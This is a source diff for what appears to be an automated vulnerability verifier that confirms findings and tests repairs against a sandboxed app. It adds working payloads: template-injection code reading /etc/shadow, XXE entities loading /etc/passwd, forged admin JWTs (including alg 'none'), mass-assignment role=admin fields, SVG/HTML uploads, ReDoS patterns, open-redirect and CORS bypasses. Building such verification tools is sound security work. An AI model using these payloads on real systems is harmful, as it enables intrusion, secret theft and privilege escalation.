@@ -118,6 +118,16 @@ impl Canary {
         }
     }
 
+    /// A per-run host outside the app that no resolver answers (`.invalid`): where a redirect or a
+    /// cross-origin page the proof names comes from or goes to.
+    pub fn foreign_host(&self) -> String {
+        format!(
+            "{}.{}",
+            self.token.to_ascii_lowercase(),
+            super::sandbox::FOREIGN_HOST
+        )
+    }
+
     pub fn callback_host(&self) -> Option<&str> {
         self.callback_host.as_deref()
     }
@@ -228,6 +238,8 @@ impl Canary {
 pub enum ComputedResponseKind {
     ShellArithmetic,
     JavaScriptArithmetic,
+    /// An expression a template engine evaluated (`<%= a*b %>`, `{{a*b}}`, `#{a*b}`).
+    TemplateExpression,
 }
 
 /// How a hit is observed, in the response or through an independent sandbox side effect.
@@ -264,6 +276,33 @@ pub enum Signal {
     /// recorded callback contains a decoded Linux identity (`uid=... gid=...`), so a bare callback
     /// or reflected token cannot satisfy the oracle.
     CommandOutputReached(String),
+    /// The application answered only after `min_ms` milliseconds (or not within the driver's
+    /// timeout) for a pattern ending in this per-run `literal`, answered the literal alone at once,
+    /// and was slow again on a repeat: the pattern's backtracking blocked its event loop.
+    SlowResponse { min_ms: u64, literal: String },
+    /// The route answered a method name every object inherits (`constructor`, `toString`)
+    /// differently from two per-run names the object does not have, which it answered alike:
+    /// the name reached the object's prototype chain, past any allowlist.
+    InheritedMember { absent: [String; 2] },
+    /// A write's response showed a field the route does not mean its client to set (`role`,
+    /// `isAdmin`) holding the value the request sent, while a field no model has (`unknown`,
+    /// per run) was dropped: the response is the stored record, not an echo of the request.
+    PersistedFields { unknown: String },
+    /// An upload named `name` (an `.html` or `.svg` the request chose) came back from the app's
+    /// own origin as a page or an image a browser renders, carrying `marker`.
+    ServedUpload { name: String, marker: String },
+    /// A token the run forged (signed with the secret the code holds, or unsigned) got past the
+    /// route's check, while the same request without a token, and with `wrong` (a token signed
+    /// with another secret) in its place, were refused.
+    ForgedTokenAccepted { wrong: String },
+    /// The response granted this per-run foreign origin (`Access-Control-Allow-Origin` echoed it
+    /// exactly) together with `Access-Control-Allow-Credentials: true`: a page there reads it
+    /// with the user's cookies.
+    CrossOriginCredentialed(String),
+    /// The response redirected (a 3xx with a `Location`) to this per-run host outside the app,
+    /// resolved the way a browser resolves the header (`//host`, `/\host` and `https://host`
+    /// all leave the app).
+    RedirectsTo(String),
 }
 
 impl Signal {
@@ -336,6 +375,15 @@ pub(super) fn attempts_preferred_with_effect(
     if probe.class == VulnClass::PathTraversal && probe.lists_dir {
         return (dir_attempts, false);
     }
+    if probe.class == VulnClass::MassAssignment {
+        return (mass_assignment_attempts(probe, canary, verb), false);
+    }
+    if probe.class == VulnClass::UnrestrictedUpload {
+        return (upload_attempts(probe, canary, verb), false);
+    }
+    if probe.class == VulnClass::JwtForgery {
+        return (forged_token_attempts(probe, canary, verb), false);
+    }
     let mut payloads = payloads(probe, canary, nonce);
     // A traversal sink that appends a fixed segment after the tainted input reads
     // `<tainted-dir>/<suffix>`, never the tainted value itself. Climb to a planted canary
@@ -386,6 +434,9 @@ pub(super) fn attempts_preferred_with_effect(
     let mut rest: Vec<Attempt> = payloads
         .into_iter()
         .flat_map(|(value, signal)| {
+            if probe.class == VulnClass::Xxe && probe.entry == Entry::Body(None) {
+                return xml_body_attempts(probe, verb, &value, &signal);
+            }
             if let Entry::Header(name) = &probe.entry
                 && probe.class == VulnClass::Ssrf
             {
@@ -687,6 +738,13 @@ pub(super) fn attempts_preferred_with_effect(
 pub fn attempt_profile(probe: &Probe, attempt: &Attempt, canary: &Canary) -> Option<&'static str> {
     match &attempt.signal {
         Signal::CommandOutputReached(_) => Some("command-output"),
+        Signal::RedirectsTo(_) => Some("foreign-redirect"),
+        Signal::CrossOriginCredentialed(_) => Some("credentialed-cors"),
+        Signal::SlowResponse { .. } => Some("slow-response"),
+        Signal::InheritedMember { .. } => Some("inherited-member"),
+        Signal::PersistedFields { .. } => Some("persisted-fields"),
+        Signal::ServedUpload { .. } => Some("served-upload"),
+        Signal::ForgedTokenAccepted { .. } => Some("forged-token"),
         Signal::ComputedResponse { .. } => Some("computed-response"),
         Signal::FileWritten(_) => Some("file-effect"),
         Signal::Base64FileRead { .. } => Some("sensitive-file"),
@@ -828,6 +886,8 @@ pub struct ReadOracle {
     pub absent_sub: Attempt,
     pub absent_sub_value: String,
     pub proof: ReadOracleProof,
+    /// Where the three values entered the request, so a variant of them can enter it the same way.
+    placement: OraclePlacement,
     /// Expensive generic extension probing. These candidates run only after the focused oracle and
     /// normal traversal payloads fail, so an unconstrained endpoint is not charged dozens of
     /// three-request differentials before trying its ordinary encoded climb.
@@ -868,7 +928,7 @@ pub fn read_oracle(probe: &Probe, canary: &Canary, nonce: u32) -> Vec<ReadOracle
     let absent_name = format!("jss-oracle-absent-{}-{nonce}", canary.token);
     // `..` segments above the filesystem root are dropped by path normalization, so a deep climb
     // reaches the root from any base depth.
-    let climb = "../".repeat(12);
+    let climb = "../".repeat(CLIMB_DEPTH);
     let mut out = Vec::new();
     // Prefer a real sensitive-file proof for a blind read. `/etc/shadow` has the strongest impact
     // when the app runs with permission to read it; `/etc/passwd` is the portable non-root fallback.
@@ -903,6 +963,7 @@ pub fn read_oracle(probe: &Probe, canary: &Canary, nonce: u32) -> Vec<ReadOracle
                     proof: ReadOracleProof::SensitiveFile {
                         path: path.to_owned(),
                     },
+                    placement: spec.clone(),
                     deferred: false,
                 });
             }
@@ -946,6 +1007,7 @@ pub fn read_oracle(probe: &Probe, canary: &Canary, nonce: u32) -> Vec<ReadOracle
                             "the handler requires the `{ext}` filename extension"
                         )),
                     },
+                    placement: spec.clone(),
                     deferred: true,
                 });
             }
@@ -988,6 +1050,7 @@ pub fn read_oracle(probe: &Probe, canary: &Canary, nonce: u32) -> Vec<ReadOracle
                             })
                         }),
                 },
+                placement: spec.clone(),
                 deferred: false,
             });
         }
@@ -998,9 +1061,36 @@ pub fn read_oracle(probe: &Probe, canary: &Canary, nonce: u32) -> Vec<ReadOracle
 /// Where a path-traversal payload enters the request: the probe's own entry, or — for a sink whose
 /// source is the whole request URL but whose file path is read from a query parameter of the parsed
 /// URL — as `?param=<value>` under a gate path.
+#[derive(Debug, Clone, PartialEq, Eq)]
 enum OraclePlacement {
     Entry,
     Query { gate: String, param: String },
+}
+
+/// How many `..` segments a read oracle climbs: more than any checkout is deep, and the excess is
+/// dropped at the filesystem root.
+const CLIMB_DEPTH: usize = 12;
+
+/// `oracle` with each of its climbed values (`../../…/etc/shadow`) written as the absolute path it
+/// reaches (`/etc/shadow`) and placed in the request the same way: the bypass of a repair that
+/// rejects `..` instead of confining the path. `None` for an oracle that did not climb.
+pub fn absolute_read_variant(probe: &Probe, oracle: &ReadOracle) -> Option<ReadOracle> {
+    let climb = "../".repeat(CLIMB_DEPTH);
+    let absolute = |value: &str| value.strip_prefix(&climb).map(|rest| format!("/{rest}"));
+    let present_value = absolute(&oracle.present_value)?;
+    let absent_value = absolute(&oracle.absent_value)?;
+    let absent_sub_value = absolute(&oracle.absent_sub_value)?;
+    Some(ReadOracle {
+        present: place_oracle(probe, &oracle.placement, &present_value)?,
+        present_value,
+        absent: place_oracle(probe, &oracle.placement, &absent_value)?,
+        absent_value,
+        absent_sub: place_oracle(probe, &oracle.placement, &absent_sub_value)?,
+        absent_sub_value,
+        proof: oracle.proof.clone(),
+        placement: oracle.placement.clone(),
+        deferred: oracle.deferred,
+    })
 }
 
 /// The placements to try for a traversal probe: for a URL-sourced sink, each mined query parameter
@@ -2043,6 +2133,337 @@ fn arithmetic_proof(canary: &Canary, nonce: u32, domain: u8) -> (u32, u32, Strin
     (left, right, (left * right).to_string())
 }
 
+/// Fields a route rarely means its client to set, written the ways models name them: first with the
+/// value that grants the most (a role, a flag, a balance), which a control write without them must
+/// not show; then with the per-run token as a text value (a free-text column proves itself).
+pub(super) fn privileged_fields(token: &str) -> [Vec<(&'static str, serde_json::Value)>; 2] {
+    use serde_json::json;
+    [
+        vec![
+            ("role", json!("admin")),
+            ("isAdmin", json!(true)),
+            ("is_admin", json!(true)),
+            ("admin", json!(true)),
+            ("verified", json!(true)),
+            ("isVerified", json!(true)),
+            ("emailVerified", json!(true)),
+            ("email_verified", json!(true)),
+            ("approved", json!(true)),
+            ("balance", json!(1_000_000)),
+            ("credits", json!(1_000_000)),
+        ],
+        [
+            "role",
+            "plan",
+            "tier",
+            "accountType",
+            "userType",
+            "permissions",
+        ]
+        .into_iter()
+        .map(|name| (name, json!(token)))
+        .collect(),
+    ]
+}
+
+/// The writes of a mass-assignment proof: the route's own required fields, a field no model has
+/// (named after the per-run token), and each set of [`privileged_fields`], as a JSON body (or the
+/// query, for a route that writes its whole query).
+fn mass_assignment_attempts(probe: &Probe, canary: &Canary, verb: &'static str) -> Vec<Attempt> {
+    let unknown = format!("jss_{}", canary.token);
+    let signal = Signal::PersistedFields {
+        unknown: unknown.clone(),
+    };
+    let target = fill_remaining(&probe.path, &probe.path_fillers);
+    privileged_fields(&canary.token)
+        .into_iter()
+        .map(|fields| {
+            let mut object = serde_json::Map::new();
+            for (name, value) in probe.siblings.iter().chain(&probe.body_requires) {
+                object.insert(name.clone(), serde_json::Value::String(value.clone()));
+            }
+            object.insert(
+                unknown.clone(),
+                serde_json::Value::String(canary.token.clone()),
+            );
+            for (name, value) in fields {
+                object.entry(name.to_owned()).or_insert(value);
+            }
+            match &probe.entry {
+                Entry::Query(_) => {
+                    let query = object
+                        .iter()
+                        .map(|(name, value)| {
+                            let text = match value {
+                                serde_json::Value::String(text) => text.clone(),
+                                other => other.to_string(),
+                            };
+                            format!("{}={}", encode(name), encode(&text))
+                        })
+                        .collect::<Vec<_>>()
+                        .join("&");
+                    let separator = if target.contains('?') { '&' } else { '?' };
+                    Attempt {
+                        verb,
+                        target: format!("{target}{separator}{query}"),
+                        body: None,
+                        headers: Vec::new(),
+                        signal: signal.clone(),
+                    }
+                }
+                entry => {
+                    let body = match entry {
+                        Entry::Body(Some(field)) => {
+                            let mut outer = serde_json::Map::new();
+                            outer.insert(field.clone(), serde_json::Value::Object(object));
+                            serde_json::Value::Object(outer)
+                        }
+                        _ => serde_json::Value::Object(object),
+                    };
+                    Attempt {
+                        verb,
+                        target: target.clone(),
+                        body: Some(body.to_string()),
+                        headers: vec![("Content-Type".to_owned(), "application/json".to_owned())],
+                        signal: signal.clone(),
+                    }
+                }
+            }
+        })
+        .collect()
+}
+
+/// HMAC-SHA256 (RFC 2104), the signature of an `HS256` token.
+fn hmac_sha256(key: &[u8], message: &[u8]) -> [u8; 32] {
+    use sha2::{Digest, Sha256};
+    let mut block = [0_u8; 64];
+    let digest;
+    let key = if key.len() > 64 {
+        digest = Sha256::digest(key);
+        digest.as_slice()
+    } else {
+        key
+    };
+    for (slot, byte) in block.iter_mut().zip(key) {
+        *slot = *byte;
+    }
+    let inner_pad: Vec<u8> = block.iter().map(|b| b ^ 0x36).collect();
+    let outer_pad: Vec<u8> = block.iter().map(|b| b ^ 0x5c).collect();
+    let inner = Sha256::new()
+        .chain_update(&inner_pad)
+        .chain_update(message)
+        .finalize();
+    Sha256::new()
+        .chain_update(&outer_pad)
+        .chain_update(inner)
+        .finalize()
+        .into()
+}
+
+/// A JSON Web Token with `claims`, signed `HS256` with `secret`, or unsigned (`none`).
+pub(super) fn forge_token(claims: &serde_json::Value, secret: Option<&str>) -> String {
+    let encode = |bytes: &[u8]| base64(bytes, true).trim_end_matches('=').to_owned();
+    let header = match secret {
+        Some(_) => r#"{"alg":"HS256","typ":"JWT"}"#,
+        None => r#"{"alg":"none","typ":"JWT"}"#,
+    };
+    let unsigned = format!(
+        "{}.{}",
+        encode(header.as_bytes()),
+        encode(claims.to_string().as_bytes())
+    );
+    match secret {
+        Some(secret) => {
+            let signature = hmac_sha256(secret.as_bytes(), unsigned.as_bytes());
+            format!("{unsigned}.{}", encode(&signature))
+        }
+        None => format!("{unsigned}."),
+    }
+}
+
+/// Requests carrying a token the run forged for a user named after the per-run token, with the
+/// claims apps commonly read for identity and role, in an `Authorization: Bearer` header and in
+/// the cookies apps commonly keep one in. The refused twin is signed with another secret.
+fn forged_token_attempts(probe: &Probe, canary: &Canary, verb: &'static str) -> Vec<Attempt> {
+    let Some(forge) = &probe.token_forge else {
+        return Vec::new();
+    };
+    let now = std::time::SystemTime::now()
+        .duration_since(std::time::UNIX_EPOCH)
+        .map_or(0, |d| d.as_secs());
+    let user = format!("jss{}", canary.token);
+    let claims = serde_json::json!({
+        "sub": "1", "id": 1, "userId": 1, "_id": "1", "uid": 1,
+        "username": user, "email": format!("{user}@example.com"), "name": user,
+        "role": "admin", "isAdmin": true, "admin": true,
+        "iat": now, "exp": now + 3600,
+    });
+    let token = match forge {
+        super::plan::TokenForge::Secret(secret) => forge_token(&claims, Some(secret)),
+        super::plan::TokenForge::Unsigned => forge_token(&claims, None),
+    };
+    let wrong = forge_token(&claims, Some(&format!("not-{}", canary.token)));
+    let signal = Signal::ForgedTokenAccepted { wrong };
+    let target = fill_remaining(&probe.path, &probe.path_fillers);
+    let mut out = vec![Attempt {
+        verb,
+        target: target.clone(),
+        body: None,
+        headers: vec![("Authorization".to_owned(), format!("Bearer {token}"))],
+        signal: signal.clone(),
+    }];
+    for cookie in ["token", "jwt", "access_token", "accessToken", "auth"] {
+        out.push(Attempt {
+            verb,
+            target: target.clone(),
+            body: None,
+            headers: vec![("Cookie".to_owned(), format!("{cookie}={token}"))],
+            signal: signal.clone(),
+        });
+    }
+    out
+}
+
+/// Uploads of a page the browser renders, named with the per-run token: an `.html` document, then
+/// an `.svg` image (an extension list that forgets SVG lets it through), under the route's own file
+/// field first and then the names upload forms commonly use.
+fn upload_attempts(probe: &Probe, canary: &Canary, verb: &'static str) -> Vec<Attempt> {
+    let marker = format!("JSSUPLOAD {}", canary.token);
+    let mut fields: Vec<String> = probe
+        .multipart
+        .as_ref()
+        .map(|form| form.file_fields.clone())
+        .unwrap_or_default();
+    if let Entry::Body(Some(field)) = &probe.entry {
+        fields.push(field.clone());
+    }
+    for common in [
+        "file",
+        "upload",
+        "avatar",
+        "image",
+        "photo",
+        "attachment",
+        "document",
+        "files",
+    ] {
+        fields.push(common.to_owned());
+    }
+    let mut seen = std::collections::BTreeSet::new();
+    fields.retain(|field| seen.insert(field.clone()));
+    let target = fill_remaining(&probe.path, &probe.path_fillers);
+    let boundary = format!("jsspector{}", canary.token);
+    let documents = [
+        (
+            "html",
+            "text/html",
+            format!("<!doctype html><html><body><p>{marker}</p></body></html>"),
+        ),
+        (
+            "svg",
+            "image/svg+xml",
+            format!(
+                "<svg xmlns=\"http://www.w3.org/2000/svg\"><text y=\"20\">{marker}</text></svg>"
+            ),
+        ),
+    ];
+    let mut out = Vec::new();
+    for (extension, content_type, document) in &documents {
+        let name = format!("jss-{}.{extension}", canary.token);
+        for field in &fields {
+            let mut body = String::new();
+            for (sibling, value) in probe.siblings.iter().chain(&probe.body_requires) {
+                body.push_str(&format!(
+                    "--{boundary}\r\nContent-Disposition: form-data; name=\"{sibling}\"\r\n\r\n{value}\r\n"
+                ));
+            }
+            body.push_str(&format!(
+                "--{boundary}\r\nContent-Disposition: form-data; name=\"{field}\"; filename=\"{name}\"\r\nContent-Type: {content_type}\r\n\r\n{document}\r\n--{boundary}--\r\n"
+            ));
+            out.push(Attempt {
+                verb,
+                target: target.clone(),
+                body: Some(body),
+                headers: vec![(
+                    "Content-Type".to_owned(),
+                    format!("multipart/form-data; boundary={boundary}"),
+                )],
+                signal: Signal::ServedUpload {
+                    name: name.clone(),
+                    marker: marker.clone(),
+                },
+            });
+        }
+    }
+    out
+}
+
+/// How long a pattern must keep the application from answering before it counts as blocking it.
+pub(super) const REDOS_SLOW_MS: u64 = 2_000;
+
+/// Patterns whose backtracking grows as a polynomial of the subject's length, ending in the
+/// per-run token so they never match: `(?:.*){k}token` then the same written out (`.*.*…token`,
+/// for a check that rejects braces or groups). Raising `k` one step multiplies the time by a few
+/// times, so the first slow step blocks the app for seconds, not hours, whatever text the route
+/// matches it against; a route that matches only a few characters never gets slow.
+fn redos_payloads(canary: &Canary) -> Vec<(String, Signal)> {
+    let literal = canary.token.clone();
+    let signal = Signal::SlowResponse {
+        min_ms: REDOS_SLOW_MS,
+        literal: literal.clone(),
+    };
+    (3..=24)
+        .map(|k| format!("(?:.*){{{k}}}{literal}"))
+        .chain((3..=24).map(|k| format!("{}{literal}", ".*".repeat(k))))
+        .map(|value| (value, signal.clone()))
+        .collect()
+}
+
+/// The ways a template engine evaluates a JavaScript expression and writes its value: EJS,
+/// Lodash, Underscore and Eta (`<%= %>`), Lodash's ES delimiter (`${}`), Pug (`#{}` in a tag's
+/// text), Nunjucks (`{{ }}`, which reaches JavaScript through a function's constructor) and doT
+/// (`{{= }}`). Handlebars evaluates no expression and has no entry here.
+fn template_wrappers(expression: &str) -> [String; 5] {
+    let quoted = expression.replace('"', "\\\"");
+    [
+        format!("<%= {expression} %>"),
+        format!("${{{expression}}}"),
+        format!("p #{{{expression}}}"),
+        format!("{{{{range.constructor(\"return {quoted}\")()}}}}"),
+        format!("{{{{={expression}}}}}"),
+    ]
+}
+
+/// Template code that reads a system file through the template engine, base64-encoded, then a
+/// per-run product the engine computes: the first proves code execution, the second that the
+/// text was evaluated where code execution is closed.
+fn template_injection_payloads(canary: &Canary, nonce: u32) -> Vec<(String, Signal)> {
+    // `process.getBuiltinModule` exists from Node 22.3 and 20.16, in CommonJS and ES modules
+    // alike; `process.mainModule.require` covers older CommonJS apps.
+    let fs = "(process.getBuiltinModule?process.getBuiltinModule('fs'):process.mainModule.require('fs'))";
+    let mut out = Vec::new();
+    for path in ["/etc/shadow", "/etc/passwd"] {
+        let signal = Signal::Base64FileRead {
+            path: path.to_owned(),
+            encoded_prefix: "cm9vdDo".to_owned(), // base64("root:")
+            decoded_prefix: "root:".to_owned(),
+        };
+        let expression = format!("{fs}.readFileSync('{path}').toString('base64')");
+        for wrapped in template_wrappers(&expression) {
+            out.push((wrapped, signal.clone()));
+        }
+    }
+    let (left, right, expected) = arithmetic_proof(canary, nonce, b't');
+    let signal = Signal::ComputedResponse {
+        expected,
+        kind: ComputedResponseKind::TemplateExpression,
+    };
+    for wrapped in template_wrappers(&format!("{left}*{right}")) {
+        out.push((wrapped, signal.clone()));
+    }
+    out
+}
+
 /// The payload strings for a probe, each with the signal it would trip. A read-marker payload is
 /// confirmed in the response; a write- or call-marker payload, out of band. The command-injection
 /// arm reads the probe's shell-quote and `path.dirname` context so the separator survives the exact
@@ -2108,6 +2529,52 @@ fn payloads(probe: &Probe, canary: &Canary, nonce: u32) -> Vec<(String, Signal)>
             out
         }
         VulnClass::CommandInjection => command_injection_payloads(probe, canary, nonce),
+        VulnClass::TemplateInjection => template_injection_payloads(canary, nonce),
+        VulnClass::Redos => redos_payloads(canary),
+        // A per-run foreign origin; then the forms a weak allowlist lets through: `null` (a
+        // sandboxed frame or a `data:` page sends it), a name that only starts like a trusted one,
+        // and the HTTPS spelling.
+        VulnClass::CrossOriginAccess => {
+            let host = canary.foreign_host();
+            [
+                format!("http://{host}"),
+                "null".to_owned(),
+                format!("http://localhost.{host}"),
+                format!("https://{host}"),
+            ]
+            .into_iter()
+            .map(|origin| (origin.clone(), Signal::CrossOriginCredentialed(origin)))
+            .collect()
+        }
+        // Names every object inherits from `Object.prototype`; the per-run names it lacks are the
+        // controls.
+        VulnClass::UnsafeReflection => {
+            let signal = Signal::InheritedMember {
+                absent: [format!("{}a", canary.token), format!("{}b", canary.token)],
+            };
+            [
+                "constructor",
+                "toString",
+                "valueOf",
+                "hasOwnProperty",
+                "__lookupGetter__",
+            ]
+            .into_iter()
+            .map(|name| (name.to_owned(), signal.clone()))
+            .collect()
+        }
+        // A per-run host outside the app, written the ways a redirect leaves it: scheme-relative,
+        // a backslash a browser reads as a slash, and absolute. A check that only requires a
+        // leading `/` lets the first two through.
+        VulnClass::OpenRedirect => {
+            let host = canary.foreign_host();
+            let signal = Signal::RedirectsTo(host.clone());
+            // See [`redirect_spellings`].
+            redirect_spellings(&host)
+                .into_iter()
+                .map(|value| (value, signal.clone()))
+                .collect()
+        }
         VulnClass::CodeInjection => {
             // Prefer a recognizable read-only proof of arbitrary server-side JavaScript execution.
             // The target process base64-encodes the file so the report command can extract and
@@ -2204,6 +2671,26 @@ fn payloads(probe: &Probe, canary: &Canary, nonce: u32) -> Vec<(String, Signal)>
                 out.push((arithmetic.clone(), arithmetic_signal.clone()));
             }
             out
+        }
+        VulnClass::Xxe => {
+            // A document whose external entity names a file (or the marker URL) and whose root's
+            // text is that entity: a parser that resolves it puts the file into the document.
+            // `/etc/passwd` is an unmistakable OS-file read in the disposable Linux container; the
+            // planted canary proves the same read where the response only echoes short text; the
+            // marker URL covers a handler that never returns the document (blind XXE).
+            let passwd = Signal::ResponseContains("root:x:0:0:root:".to_owned());
+            let token = canary.service_token(nonce);
+            vec![
+                (xxe_document("file:///etc/passwd"), passwd),
+                (
+                    xxe_document(&format!("file://{}", canary.planted_file())),
+                    Signal::InResponse,
+                ),
+                (
+                    xxe_document(&canary.service_url(nonce)),
+                    Signal::ServiceReached(token),
+                ),
+            ]
         }
         VulnClass::Ssrf => {
             // Point the request at the marker service; a reachable hit is the signal.
@@ -2408,12 +2895,34 @@ pub fn benign(probe: &Probe) -> Attempt {
     // An invalid placeholder URL commonly exercises only a proxy route's error handler (HTTP 500),
     // which lets a fix that blocks every destination appear to preserve legitimate behavior. Use a
     // stable public URL so an SSRF fix must still demonstrate that ordinary outbound proxying works.
-    let value = if probe.class == VulnClass::Ssrf {
-        "https://example.com/"
-    } else {
-        ENVELOPE_PLACEHOLDER
+    let value = match probe.class {
+        VulnClass::Ssrf => "https://example.com/",
+        // A document the endpoint parses normally: a bare placeholder is no XML, so it would only
+        // ever exercise the parse-error path, which a fix that rejects every document preserves.
+        VulnClass::Xxe => XXE_BENIGN_DOCUMENT,
+        // A path on the app: the route must still redirect within it.
+        VulnClass::OpenRedirect => "/jsspector",
+        // The app's own origin: a same-origin request must still be answered.
+        VulnClass::CrossOriginAccess => "http://localhost",
+        _ => ENVELOPE_PLACEHOLDER,
     };
     benign_with_value(probe, value)
+}
+
+/// The harmless twin of the XXE request that verified, when its whole body was the document: the
+/// same route, headers and content type, carrying a well-formed document without a DTD. A raw
+/// XML body may need the exact content type its text parser was configured for, which [`place`]
+/// cannot know.
+pub(super) fn benign_from_verified_xxe(attempt: &Attempt) -> Option<Attempt> {
+    attempt
+        .body
+        .as_deref()
+        .is_some_and(|body| body.starts_with("<?xml"))
+        .then(|| Attempt {
+            body: Some(XXE_BENIGN_DOCUMENT.to_owned()),
+            signal: Signal::InResponse,
+            ..attempt.clone()
+        })
 }
 
 /// The probe's harmless request with a caller-selected value. Fix proof uses a per-session value
@@ -2437,6 +2946,75 @@ pub(super) fn benign_from_verified_ssrf(attempt: &Attempt, value: &str) -> Optio
     replace_verified_ssrf_url(attempt, value, Signal::InResponse)
 }
 
+/// The ordinary request to a fixed-upstream proxy route, for a verified SSRF whose attacker-chosen
+/// authority rode in the request path itself: a protocol-relative `//host/...` path or an
+/// absolute-form request-target. Such a route forwards to an upstream it hard-codes, so there is no
+/// harmless URL to substitute for the attacker's; its legitimate behavior is that an ordinary
+/// origin-form path still reaches the outbound request. The same verb, query, body and headers are
+/// kept, with the path replaced by `/{segment}`.
+pub(super) fn fixed_upstream_benign_from_verified_ssrf(
+    attempt: &Attempt,
+    segment: &str,
+) -> Option<Attempt> {
+    let Signal::ServiceReached(token) = &attempt.signal else {
+        return None;
+    };
+    let (path, query) = match attempt.target.split_once('?') {
+        Some((path, query)) => (path, Some(query)),
+        None => (attempt.target.as_str(), None),
+    };
+    let authority_and_path = path
+        .strip_prefix("//")
+        .or_else(|| path.strip_prefix("http://"))
+        .or_else(|| path.strip_prefix("https://"))?;
+    if !authority_and_path.contains(token.as_str()) {
+        return None;
+    }
+    let query = query.map_or_else(String::new, |query| format!("?{query}"));
+    Some(Attempt {
+        verb: attempt.verb,
+        target: format!("/{}{query}", segment.trim_start_matches('/')),
+        body: attempt.body.clone(),
+        headers: attempt.headers.clone(),
+        signal: Signal::InResponse,
+    })
+}
+
+/// The winning request with its marker token replaced by `fresh` everywhere it appears (path,
+/// query, body, headers), and the signal awaiting `fresh`. An application that remembers what it
+/// was asked (a monitor that refuses a URL it already stores, a cache, a deduplicating queue)
+/// answers a byte-identical replay before ever reaching its sink, so a proof that replays the
+/// winner several times would otherwise see the exploit "blocked" by state, not by the change.
+/// `None` when the request does not carry its token.
+pub(super) fn with_fresh_service_token(attempt: &Attempt, fresh: &str) -> Option<Attempt> {
+    let Signal::ServiceReached(token) = &attempt.signal else {
+        return None;
+    };
+    let mut changed = false;
+    let mut swap = |text: &str| {
+        if text.contains(token.as_str()) {
+            changed = true;
+            text.replace(token.as_str(), fresh)
+        } else {
+            text.to_owned()
+        }
+    };
+    let target = swap(&attempt.target);
+    let body = attempt.body.as_deref().map(&mut swap);
+    let headers = attempt
+        .headers
+        .iter()
+        .map(|(name, value)| (name.clone(), swap(value)))
+        .collect();
+    changed.then(|| Attempt {
+        verb: attempt.verb,
+        target,
+        body,
+        headers,
+        signal: Signal::ServiceReached(fresh.to_owned()),
+    })
+}
+
 /// Preserve the winning request but point its attacker-controlled URL at a public-looking DNS name
 /// that the sandbox resolves to its private marker. A correct SSRF fix resolves and rejects that
 /// private address at connection time; a hostname-syntax check is bypassed.
@@ -2448,6 +3026,63 @@ fn replace_verified_ssrf_url(attempt: &Attempt, value: &str, signal: Signal) -> 
     let Signal::ServiceReached(token) = &attempt.signal else {
         return None;
     };
+    replace_value_containing(attempt, token, value, signal)
+}
+
+/// The other spellings of a verified exploit that a repair must stop too: the same request with
+/// its value written each other way the class allows, or for a template the whole set of engine
+/// delimiters (a repair that rejects `<%=` must not let `{{ }}` through). Empty for a class whose
+/// payload has one form.
+pub(super) fn sibling_attempts(probe: &Probe, attempt: &Attempt, canary: &Canary) -> Vec<Attempt> {
+    if matches!(
+        probe.class,
+        VulnClass::TemplateInjection
+            | VulnClass::Redos
+            | VulnClass::UnsafeReflection
+            | VulnClass::CrossOriginAccess
+            | VulnClass::MassAssignment
+            | VulnClass::UnrestrictedUpload
+            | VulnClass::JwtForgery
+    ) {
+        return attempts(probe, canary, 1)
+            .into_iter()
+            .filter(|sibling| sibling != attempt)
+            .collect();
+    }
+    match &attempt.signal {
+        Signal::RedirectsTo(host) => redirect_spellings(host)
+            .iter()
+            .filter_map(|value| {
+                replace_value_containing(attempt, host, value, attempt.signal.clone())
+            })
+            .filter(|sibling| sibling != attempt)
+            .collect(),
+        _ => Vec::new(),
+    }
+}
+
+/// A host outside the app, written the ways a redirect target leaves it: scheme-relative, a
+/// backslash a browser reads as a slash, absolute, and a path that a URL parser normalizes to
+/// `//host` (which survives a check of the parsed URL's origin when the handler then redirects to
+/// its `pathname`).
+fn redirect_spellings(host: &str) -> [String; 5] {
+    [
+        format!("//{host}/"),
+        format!("/\\{host}/"),
+        format!("https://{host}/"),
+        format!("http://{host}/"),
+        format!("/.//{host}/"),
+    ]
+}
+
+/// `attempt` with every query, body and header value that contains `needle` replaced by
+/// `value`, carrying `signal`; None when no value contained it.
+pub(super) fn replace_value_containing(
+    attempt: &Attempt,
+    token: &str,
+    value: &str,
+    signal: Signal,
+) -> Option<Attempt> {
     let mut changed = false;
 
     let target = if let Some((path, query)) = attempt.target.split_once('?') {
@@ -2551,6 +3186,7 @@ pub fn response_control(probe: &Probe) -> Attempt {
     let value = match probe.class {
         VulnClass::CodeInjection => "0",
         VulnClass::CommandInjection => "true",
+        VulnClass::Xxe => XXE_BENIGN_DOCUMENT,
         _ => ENVELOPE_PLACEHOLDER,
     };
     place(
@@ -2559,6 +3195,48 @@ pub fn response_control(probe: &Probe) -> Attempt {
         value,
         Signal::InResponse,
     )
+}
+
+/// An XML document declaring one external entity that resolves to `uri`, referenced as the root
+/// element's whole text.
+fn xxe_document(uri: &str) -> String {
+    format!(
+        "<?xml version=\"1.0\"?>\n<!DOCTYPE jss [<!ENTITY jss SYSTEM \"{uri}\">]>\n<jss>&jss;</jss>\n"
+    )
+}
+
+/// A well-formed document without a DTD: what an XML endpoint's legitimate client sends.
+pub(super) const XXE_BENIGN_DOCUMENT: &str = "<?xml version=\"1.0\"?>\n<jss>jsspector</jss>\n";
+
+/// The content types an XML endpoint reads a raw document body as: the XML media types, and the
+/// plain text a bare `express.text()` (or `bodyParser.text()`) parses by default.
+const XML_BODY_TYPES: [&str; 3] = ["application/xml", "text/xml", "text/plain"];
+
+/// An XML document that is the whole request body (`parseXml(req.body)` behind a text or raw body
+/// parser): sent raw, once per content type such a parser may be configured for, never as JSON.
+fn xml_body_attempts(
+    probe: &Probe,
+    verb: &'static str,
+    value: &str,
+    signal: &Signal,
+) -> Vec<Attempt> {
+    let base = place(probe, verb, value, signal.clone());
+    XML_BODY_TYPES
+        .iter()
+        .map(|content_type| {
+            let mut headers: Vec<(String, String)> = base
+                .headers
+                .iter()
+                .filter(|(name, _)| !name.eq_ignore_ascii_case("Content-Type"))
+                .cloned()
+                .collect();
+            headers.push(("Content-Type".to_owned(), (*content_type).to_owned()));
+            Attempt {
+                headers,
+                ..base.clone()
+            }
+        })
+        .collect()
 }
 
 fn place(probe: &Probe, verb: &'static str, value: &str, signal: Signal) -> Attempt {
@@ -2573,6 +3251,11 @@ fn place(probe: &Probe, verb: &'static str, value: &str, signal: Signal) -> Atte
             for (key, val) in &probe.siblings {
                 target = format!("{target}&{}={}", encode(key), encode(val));
             }
+        }
+        // The document is the whole body (`parseXml(req.body)`): raw XML, never a JSON string.
+        Entry::Body(None) if probe.class == VulnClass::Xxe => {
+            body = Some(value.to_owned());
